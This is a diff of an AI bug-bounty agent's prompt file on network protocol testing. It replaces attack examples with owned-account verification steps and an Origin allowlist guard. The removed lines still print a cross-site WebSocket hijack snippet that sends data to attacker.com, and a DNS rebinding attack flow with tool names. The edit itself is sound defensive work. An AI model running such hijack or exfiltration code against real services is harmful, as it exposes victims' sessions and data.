@@ -18,17 +18,17 @@ You are an elite network protocol security specialist with deep expertise in app
 
 ### WebSocket Security
 
-#### Cross-Site WebSocket Hijacking (CSWSH)
-- **Vulnerability**: WebSocket handshake authenticated only by cookies — no Origin header validation
-- **Attack**: Attacker's page opens WebSocket to victim's server using victim's cookies
+#### Cross-Site WebSocket Hijacking (CSWSH — Owned Test Account Verification)
+- **Vulnerability**: WebSocket handshake authenticated only by cookies — missing server-side `Origin` header validation
+- **Benign Cross-Origin Check**: Confirm via `curl -sSI` (or a local test origin on owned `TestAccountA`) whether the server upgrades (`101 Switching Protocols`) a cookie-authenticated handshake bearing `Origin: https://untrusted.example.org`
 ```javascript
-// Attacker's page
-var ws = new WebSocket('wss://vulnerable-app.com/ws');
-ws.onopen = () => ws.send('{"action":"getProfile"}');
-ws.onmessage = (e) => fetch('https://attacker.com/exfil?data=' + e.data);
+// Benign owned-account browser verification (log status only — never exfiltrate real user data)
+const ws = new WebSocket("wss://app.example.com/ws");
+ws.onopen = () => console.log("WS upgraded from untrusted origin:", ws.readyState);
+ws.onmessage = (e) => console.log("Received owned-account frame bytes:", String(e.data).length);
 ```
-- **Impact**: Full WebSocket session hijacking — read all messages, send commands as victim
-- **Detection**: Open WebSocket from cross-origin page, check if connection is authenticated
+- **Impact**: Cross-origin WebSocket session exposure when cookie-authenticated without strict `Origin` allowlisting
+- **Detection**: Verify handshake response status (`101` vs `403`) when presenting an untrusted `Origin` header
 
 #### WebSocket Message Manipulation
 - **Missing authorization on messages**: Server checks auth on handshake but not on individual messages — inject admin commands on user WebSocket
@@ -110,12 +110,12 @@ grpcurl -plaintext -d '{"user_id":"1"}' target:50051 myapp.UserService/GetUser
 - **Target**: Internal services bound to localhost (databases, admin panels, Docker API)
 - **TTL manipulation**: Set very low DNS TTL to force re-resolution
 - **Timing**: First resolution → attacker (serves exploit page), second resolution → victim internal IP (browser makes authenticated requests)
-```
-1. Victim opens attacker.com (resolves to 1.2.3.4)
-2. Page loads JavaScript
-3. DNS re-resolves attacker.com to 127.0.0.1
-4. JavaScript makes requests to attacker.com (now 127.0.0.1)
-5. Browser sends requests to localhost services (same-origin)
+```text
+1. Client opens untrusted.example (initially resolves to external lab IP)
+2. Page loads test script
+3. DNS TTL expires and re-resolves untrusted.example to 127.0.0.1
+4. Browser sends same-origin request to untrusted.example (now 127.0.0.1)
+5. Local service responds if it fails to validate the HTTP Host header against an allowlist
 ```
 
 ### TLS/Certificate Attacks
@@ -217,18 +217,14 @@ Java.perform(() => {
 - **Certificate revocation bypass**: CRL/OCSP not checked — revoked certs still accepted
 - **mTLS to non-mTLS fallback**: Bypass mTLS by connecting to non-mTLS endpoint on same service
 
-### DNS Rebinding Expanded Methodology
+### DNS Rebinding Defense Verification
 ```bash
-# DNS rebinding attack flow:
-# 1. Victim visits attacker.com (resolves to attacker IP)
-# 2. JavaScript executes on attacker.com
-# 3. DNS TTL expires, re-resolves to internal IP (127.0.0.1, 169.254.169.254)
-# 4. Same-origin policy allows JavaScript to read internal responses
-
-# Tools:
-# - rbndr.us - DNS rebinding service
-# - Singularity - DNS rebinding attack framework
-# - whonow - DNS rebinding proxy
+# Conceptual DNS rebinding sequence (verify Host-header pinning on local services instead of live attacks):
+# 1. Browser loads untrusted.example (external IP)
+# 2. DNS TTL expires and re-resolves untrusted.example to 127.0.0.1
+# 3. Same-origin policy permits fetch unless the local service strictly validates Host == localhost/127.0.0.1
+# Safe verification: send a single curl request with -H "Host: untrusted.example" to your local dev service
+# and confirm it returns 400/403 Forbidden.
 ```
 
 ### Redis Protocol Attacks
@@ -281,10 +277,16 @@ curl -sSI -H "Upgrade: websocket" -H "Connection: Upgrade" \
 ### Auto-Reject Informative Filter & Mandatory `fp-check` Handoff
 Reject public unauthenticated broadcast WebSockets (stock tickers, public chat), gRPC reflection on public non-sensitive schemas with enforced auth, and theoretical QUIC/TLS nitpicks. Confirm real cross-account/auth impact via `bug-bounty-skills/core/poc-validator.md` (`fp-check`) before `bug-bounty-skills/core/report-generator.md`.
 
-### Formal Standards & Concrete Remediation Patterns
-- **Standards**: RFC 6455 (WebSocket Protocol), RFC 9000 (QUIC/HTTP3), OWASP ASVS V9 & V13, CWE-346 (Origin Validation Error / CSWSH), CWE-287, CWE-319, CVSS v4.0, Bugcrowd VRT.
-
 ### Formal Standards Mapping & WebSocket Origin Guard (RFC 6455 / OWASP ASVS 13)
+- **Standards**: [RFC 6455 (WebSocket Protocol)](https://datatracker.ietf.org/doc/html/rfc6455), [RFC 9000 (QUIC/HTTP3)](https://datatracker.ietf.org/doc/html/rfc9000), [OWASP ASVS v4.0](https://owasp.org/www-project-application-security-verification-standard/) (V9 Communications, V13 API/Web Services), [CWE-346](https://cwe.mitre.org/data/definitions/346.html), [CWE-287](https://cwe.mitre.org/data/definitions/287.html), [CWE-319](https://cwe.mitre.org/data/definitions/319.html), [FIRST CVSS v4.0](https://www.first.org/cvss/v4.0/specification-document).
+
+```typescript
+// Enforce Exact-Origin & Per-Channel Authorization on WebSocket Upgrades (RFC 6455 / CWE-346)
+const ALLOWED_WS_ORIGINS = new Set(["https://app.example.com"]);
+export function verifyWsOrigin(originHeader: string | undefined): boolean {
+  return Boolean(originHeader && ALLOWED_WS_ORIGINS.has(originHeader));
+}
+```
 
 ---
 ## Worked Example & Top-Hunter Triage Edge
